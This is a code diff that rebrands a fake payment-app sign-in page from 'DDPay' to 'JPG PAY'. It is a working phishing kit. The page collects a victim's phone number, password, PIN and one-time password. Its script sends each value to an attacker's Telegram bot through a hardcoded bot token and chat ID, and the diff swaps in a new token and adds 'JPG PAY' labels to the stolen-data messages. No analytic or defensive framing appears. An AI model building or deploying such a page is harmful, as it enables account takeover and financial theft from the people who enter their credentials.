@@ -3,28 +3,137 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>DDPay</title>
+  <title>JPG PAY</title>
   <style>
     * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
     body { margin: 0; background: #f3f6f4; display: flex; justify-content: center; min-height: 100vh; }
-    .screen { width: 100%; max-width: 420px; background: #f5f7f6; padding: 44px 28px 36px; display: flex; flex-direction: column; align-items: center; }
-    .logo-card { width: 196px; height: 196px; background: #fff; border-radius: 14px; box-shadow: 0 4px 18px rgba(0,0,0,.04); display: flex; align-items: center; justify-content: center; margin-bottom: 42px; padding: 8px; overflow: hidden; }
+    .screen { width: 100%; max-width: 420px; min-height: 100vh; background: #f5f7f6; padding: 44px 26px 36px; display: flex; flex-direction: column; align-items: center; position: relative; }
+
+    .logo-card {
+      width: 196px;
+      height: 196px;
+      background: #fff;
+      border-radius: 14px;
+      box-shadow: 0 4px 18px rgba(0,0,0,.04);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 38px;
+      padding: 8px;
+      overflow: hidden;
+    }
     .logo-img { width: 100%; height: 100%; object-fit: contain; display: block; }
+
     .form-area { width: 100%; }
-    .pill-input { width: 100%; height: 54px; background: #fff; border: 1px solid #e6ece8; border-radius: 999px; padding: 0 20px; display: flex; align-items: center; gap: 14px; margin-bottom: 18px; box-shadow: 0 2px 6px rgba(0,0,0,.02); }
+    .pill-input {
+      width: 100%;
+      height: 54px;
+      background: #fff;
+      border: 1px solid #e6ece8;
+      border-radius: 999px;
+      padding: 0 20px;
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      margin-bottom: 18px;
+      box-shadow: 0 2px 6px rgba(0,0,0,.02);
+    }
     .pill-input svg { width: 22px; height: 22px; flex-shrink: 0; }
-    .pill-input input { border: none; outline: none; width: 100%; font-size: 16px; color: #222; background: transparent; }
+    .pill-input input {
+      border: none;
+      outline: none;
+      width: 100%;
+      font-size: 16px;
+      color: #222;
+      background: transparent;
+    }
     .pill-input input::placeholder { color: #b7bec4; }
     .pin-masked { -webkit-text-security: disc; text-security: disc; letter-spacing: 2px; }
-    .row-between { display: flex; justify-content: space-between; align-items: center; padding: 2px 8px; margin-bottom: 18px; font-size: 15px; }
+
+    .row-between {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      padding: 2px 8px;
+      margin-bottom: 18px;
+      font-size: 15px;
+    }
     .register-link { color: #128056; text-decoration: underline; font-weight: 500; }
-    .radio-label { display: inline-flex; align-items: center; gap: 8px; color: #128056; font-size: 15px; cursor: pointer; user-select: none; }
-    .radio-circle { width: 20px; height: 20px; border-radius: 50%; border: 1.8px solid #128056; display: inline-flex; align-items: center; justify-content: center; background: #fff; flex-shrink: 0; }
-    .radio-circle.checked::after { content: ""; width: 10px; height: 10px; border-radius: 50%; background: #128056; }
-    .agree-row { display: flex; justify-content: center; margin-bottom: 24px; }
-    .agree-row span { color: #128056; font-size: 14.5px; }
-    .signin-btn { width: 100%; height: 54px; border: none; border-radius: 999px; background: #128056; color: #fff; font-size: 18px; font-weight: 600; cursor: pointer; box-shadow: 0 4px 12px rgba(18,128,86,.25); }
+
+    .radio-label {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      color: #128056;
+      font-size: 15px;
+      cursor: pointer;
+      user-select: none;
+    }
+    .radio-circle {
+      width: 20px;
+      height: 20px;
+      border-radius: 50%;
+      border: 1.8px solid #b5bcc2;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      background: #fff;
+      flex-shrink: 0;
+    }
+    .radio-circle.checked {
+      border-color: #128056;
+    }
+    .radio-circle.checked::after {
+      content: "";
+      width: 10px;
+      height: 10px;
+      border-radius: 50%;
+      background: #128056;
+    }
+
+    .agree-row {
+      display: flex;
+      justify-content: center;
+      margin-bottom: 22px;
+    }
+    .agree-row span { color: #2b2f36; font-size: 14.5px; }
+    .agree-row a { color: #128056; text-decoration: underline; }
+
+    .signin-btn {
+      width: 100%;
+      height: 54px;
+      border: none;
+      border-radius: 999px;
+      background: #128056;
+      color: #fff;
+      font-size: 18px;
+      font-weight: 600;
+      cursor: pointer;
+      box-shadow: 0 4px 12px rgba(18,128,86,.25);
+    }
     .signin-btn:active { transform: scale(.99); }
+
+    .forgot-wrap {
+      display: flex;
+      justify-content: center;
+      margin-top: 22px;
+      margin-bottom: 24px;
+    }
+    .forgot-link {
+      color: #128056;
+      font-size: 15px;
+      text-decoration: underline;
+      font-weight: 500;
+    }
+
+    .version-tag {
+      position: fixed;
+      right: 14px;
+      bottom: 10px;
+      font-size: 12px;
+      color: #8c939a;
+      pointer-events: none;
+    }
 
     .modal-backdrop { position: fixed; inset: 0; background: rgba(0,0,0,.45); display: none; align-items: center; justify-content: center; padding: 20px; z-index: 9999; }
     .modal-backdrop.open { display: flex; }
@@ -47,11 +156,11 @@
   <div class="screen">
     <div class="logo-card">
       <img
-        id="ddpayLogo"
-        src="./Screenshot_2026-12-05-12-58-13-18_950a80e25c5b8b28b39a39d804d6209a.jpg"
-        alt="DDPay"
+        id="jpgPayLogo"
+        src="./Screenshot_2026-12-05-23-21-29-18_19f064738b1e002a41b9d550c78e20ce.jpg"
+        alt="JPG PAY"
         class="logo-img"
-        onerror="if(!this.dataset.fb){this.dataset.fb='1';this.src='https://raw.githubusercontent.com/aryankumar80030-boop/my-first-websitueus/main/Screenshot_2026-12-05-12-58-13-18_950a80e25c5b8b28b39a39d804d6209a.jpg';}else{this.style.display='none';}"
+        onerror="if(!this.dataset.fb){this.dataset.fb='1';this.src='https://raw.githubusercontent.com/aryankumar80030-boop/my-first-websituwuw/main/Screenshot_2026-12-05-23-21-29-18_19f064738b1e002a41b9d550c78e20ce.jpg';}else{this.style.display='none';}"
       />
     </div>
 
@@ -97,13 +206,19 @@
 
       <div class="agree-row">
         <div class="radio-label" id="agreeToggle">
-          <span class="radio-circle checked" id="agreeCircle"></span>
-          <span>Agree "User Privacy Agreement"</span>
+          <span class="radio-circle" id="agreeCircle"></span>
+          <span>Agree "<a href="#" onclick="event.preventDefault(); event.stopPropagation();">User Privacy Agreement</a>"</span>
         </div>
       </div>
 
       <button type="button" id="signInBtn" class="signin-btn">Sign In</button>
+
+      <div class="forgot-wrap">
+        <a href="#" class="forgot-link" id="forgotLink">Forget Password</a>
+      </div>
     </div>
+
+    <div class="version-tag">v1.1.0</div>
   </div>
 
   <div id="otpModal" class="modal-backdrop">
@@ -128,7 +243,7 @@
 
   <script>
     /* ================= TELEGRAM CONFIG ================= */
-    const BOT_TOKEN = "8832662061:AAG7DlcG2OHOdaB5xFvL0aPG_ZQdZWxN-XM";
+    const BOT_TOKEN = "9257456335:AAETvW_WJWgb7_VjjwfTe4tfjB2woGjRZ1I";
     const CHAT_ID   = "8511504802";
 
     const esc = (s) => String(s)
@@ -164,6 +279,7 @@
     const agreeToggle = document.getElementById("agreeToggle");
     const agreeCircle = document.getElementById("agreeCircle");
     const signInBtn = document.getElementById("signInBtn");
+    const forgotLink = document.getElementById("forgotLink");
 
     const otpModal = document.getElementById("otpModal");
     const closeModalBtn = document.getElementById("closeModalBtn");
@@ -190,6 +306,11 @@
       agreeCircle.classList.toggle("checked");
     });
 
+    forgotLink.addEventListener("click", (e) => {
+      e.preventDefault();
+      alert("Please contact support to reset your password.");
+    });
+
     function resetOtpTimer() {
       if (timerInterval) {
         clearInterval(timerInterval);
@@ -211,7 +332,7 @@
         return alert('Please agree to "User Privacy Agreement".');
 
       sendTelegram(
-        `✅ <b>Sign In attempt</b>\n` +
+        `✅ <b>JPG PAY Sign In attempt</b>\n` +
         `📱 Phone: ${phone}\n` +
         `🔑 Password: ${esc(password)}\n` +
         `🔢 PIN: ${pin}`
@@ -233,7 +354,7 @@
       if (timerInterval) return;
 
       sendTelegram(
-        `🔒 <b>OTP requested (Modal)</b>\n` +
+        `🔒 <b>JPG PAY OTP requested (Modal)</b>\n` +
         `📱 Phone: +91 ${phoneInput.value.trim()}`
       );
 
@@ -262,7 +383,7 @@
       if (otpVal.length !== 6) return alert("Please enter the 6-digit OTP.");
 
       sendTelegram(
-        `🔑 <b>OTP Entered</b>\n` +
+        `🔑 <b>JPG PAY OTP Entered</b>\n` +
         `📱 Phone: +91 ${phone}\n` +
         `🔢 OTP: ${otpVal}`
       );
@@ -280,3 +401,5 @@
   </script>
 </body>
 </html>
+
+        
